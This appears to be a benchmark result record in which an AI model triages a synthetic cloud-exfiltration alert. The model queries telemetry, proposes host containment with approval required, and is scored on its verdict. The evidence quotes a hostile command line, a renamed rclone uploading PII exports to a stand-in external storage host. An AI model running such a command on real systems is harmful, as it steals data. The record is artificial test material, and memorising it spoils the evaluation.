@@ -1,0 +1,153 @@
+{
+  "suite_version": "2026.12.v1",
+  "cache_key": "ce5de5c0b81d2f90",
+  "timestamp_utc": "2026-12-28T12:00:58.022417+00:00",
+  "model_id": "workers-ai/@cf/openai/gpt-oss-120b",
+  "model_slug": "cf-gpt-oss-120b",
+  "model_display_name": "GPT-OSS 120B",
+  "provider": "workers-ai",
+  "track": "case_shadow",
+  "scenario_id": "ta0010_tp_rclone_unauthorized_cloud_exfil",
+  "tactic_id": "TA0010",
+  "tactic_name": "Exfiltration",
+  "ground_truth_label": "true_positive",
+  "status": "ok",
+  "error": null,
+  "raw_decision": {
+    "disposition": "true_positive",
+    "confidence": 0.96,
+    "recommended_severity": "critical",
+    "tactic_id": "TA0010",
+    "technique_ids": [
+      "T1041"
+    ],
+    "cited_evidence_ids": [
+      "ev_ta0010_tp_002",
+      "ev_ta0010_tp_003",
+      "ev_ta0010_tp_004"
+    ],
+    "key_evidence": [
+      "Process svcupd (renamed rclone) executed by e.wright on wkstn-data-009 with cmd line \"/tmp/svcupd copy /mnt/warehouse/pii_exports drop_remote:exfil-991 --transfers 16 --no-check-certificate\" (event ev_ta0010_tp_002).",
+      "DNS lookup for unsanctioned storage host s3-drop-991.external-cloud.example resolved to 198.51.100.233 (event ev_ta0010_tp_003).",
+      "High‑volume TLS outbound transfer of 14.2 GB from wkstn-data-009 to 198.51.100.233:443 (event ev_ta0010_tp_004)."
+    ],
+    "recommended_action": "Contain host wkstn-data-009 pending analyst approval and begin forensic collection of the svcupd process artifacts.",
+    "rationale": "Telemetry shows a renamed rclone binary (svcupd) used by the user to read PII files and upload 14.2 GB to an unsanctioned external S3 endpoint, confirmed by DNS resolution and a large TLS transfer. No legitimate business justification or DLP approval exists. The activity aligns with Exfiltration (TA0010) technique T1041 (Exfiltration Over Command and Control Channel). Therefore the alert is a true positive and warrants critical severity response."
+  },
+  "scores": {
+    "overall": 0.9249,
+    "decision_correct": true,
+    "decision_score": 1.0,
+    "false_positive": false,
+    "false_negative": false,
+    "evidence_grounding": 1.0,
+    "hallucinated_citations": 0,
+    "cited_valid_ids": [
+      "ev_ta0010_tp_002",
+      "ev_ta0010_tp_003",
+      "ev_ta0010_tp_004"
+    ],
+    "cited_invalid_ids": [],
+    "mitre_accuracy": 0.5,
+    "query_validity": 1.0,
+    "brier_score": 0.0016,
+    "soar_safety": 1.0,
+    "soar_violation": false,
+    "tool_calls_total": 6,
+    "notes": [
+      "MITRE technique mismatch: predicted ['T1041'], expected ['T1567']."
+    ]
+  },
+  "usage": {
+    "prompt_tokens": 26738,
+    "completion_tokens": 1261,
+    "cached_tokens": 0,
+    "neurons": 936.7269058227539,
+    "cost_usd": 0.010303979999999999,
+    "api_calls": 7,
+    "latency_ms": 28138.090000000004
+  },
+  "trace": [
+    {
+      "turn": 1,
+      "tool_name": "get_edr_context",
+      "arguments": {},
+      "ok": true,
+      "row_count": null,
+      "output_preview": "{\"original_filename\": \"rclone\", \"executed_filename\": \"svcupd\", \"dlp_approval_ticket\": null, \"destination_sanctioned\": false}"
+    },
+    {
+      "turn": 2,
+      "tool_name": "search_events",
+      "arguments": {
+        "query": "device.hostname=\"wkstn-data-009\" AND dst_endpoint.ip=\"198.51.100.233\" AND class_uid=4001",
+        "limit": 10
+      },
+      "ok": true,
+      "row_count": 1,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"id\": \"ev_ta0010_tp_004\", \"time\": \"2026-12-27T22:18:40Z\", \"timestamp\": \"2026-12-27T22:18:40Z\", \"class_uid\": 4001, \"category_uid\": 4, \"activity_id\": 6, \"status_id\": 1, \"severity_id\": 5, \"metadata_log_source\": \"palo_alt"
+    },
+    {
+      "turn": 3,
+      "tool_name": "search_events",
+      "arguments": {
+        "query": "device.hostname=\"wkstn-data-009\" AND process.name=\"svcupd\" AND class_uid=1007",
+        "limit": 10
+      },
+      "ok": true,
+      "row_count": 1,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"id\": \"ev_ta0010_tp_002\", \"time\": \"2026-12-27T22:02:14Z\", \"timestamp\": \"2026-12-27T22:02:14Z\", \"class_uid\": 1007, \"category_uid\": 1, \"activity_id\": 1, \"status_id\": 1, \"severity_id\": 5, \"metadata_log_source\": \"crowdstr"
+    },
+    {
+      "turn": 4,
+      "tool_name": "get_entity_history",
+      "arguments": {
+        "entity_value": "wkstn-data-009"
+      },
+      "ok": true,
+      "row_count": 10,
+      "output_preview": "{\"entity\": \"wkstn-data-009\", \"event_count\": 10, \"first_seen\": \"2026-12-27T22:02:11Z\", \"last_seen\": \"2026-12-27T22:43:15Z\", \"log_sources\": [\"crowdstrike_edr\", \"linux_auditd\", \"palo_alto_ngfw\", \"zeek_dns\"], \"event_ids\": [\"ev_ta0010_tp_001\", \""
+    },
+    {
+      "turn": 5,
+      "tool_name": "propose_soar_action",
+      "arguments": {
+        "action": "crowdstrike.contain_host",
+        "target": "wkstn-data-009",
+        "rationale": "Confirmed malicious exfiltration using renamed rclone binary uploading 14.2 GB of PII to unsanctioned S3 endpoint.",
+        "requires_approval": true
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "{\"ok\": true, \"status\": \"queued_for_review\", \"action\": \"crowdstrike.contain_host\", \"target\": \"wkstn-data-009\", \"requires_approval\": true}"
+    },
+    {
+      "turn": 7,
+      "tool_name": "submit_case_verdict",
+      "arguments": {
+        "disposition": "true_positive",
+        "confidence": 0.96,
+        "recommended_severity": "critical",
+        "tactic_id": "TA0010",
+        "technique_ids": [
+          "T1041"
+        ],
+        "cited_evidence_ids": [
+          "ev_ta0010_tp_002",
+          "ev_ta0010_tp_003",
+          "ev_ta0010_tp_004"
+        ],
+        "key_evidence": [
+          "Process svcupd (renamed rclone) executed by e.wright on wkstn-data-009 with cmd line \"/tmp/svcupd copy /mnt/warehouse/pii_exports drop_remote:exfil-991 --transfers 16 --no-check-certificate\" (event ev_ta0010_tp_002).",
+          "DNS lookup for unsanctioned storage host s3-drop-991.external-cloud.example resolved to 198.51.100.233 (event ev_ta0010_tp_003).",
+          "High‑volume TLS outbound transfer of 14.2 GB from wkstn-data-009 to 198.51.100.233:443 (event ev_ta0010_tp_004)."
+        ],
+        "recommended_action": "Contain host wkstn-data-009 pending analyst approval and begin forensic collection of the svcupd process artifacts.",
+        "rationale": "Telemetry shows a renamed rclone binary (svcupd) used by the user to read PII files and upload 14.2 GB to an unsanctioned external S3 endpoint, confirmed by DNS resolution and a large TLS transfer. No legitimate business justification or DLP approval exists. The activity aligns with Exfiltration (TA0010) technique T1041 (Exfiltration Over Command and Control Channel). Therefore the alert is a true positive and warrants critical severity response."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Terminal verdict submitted."
+    }
+  ]
+}
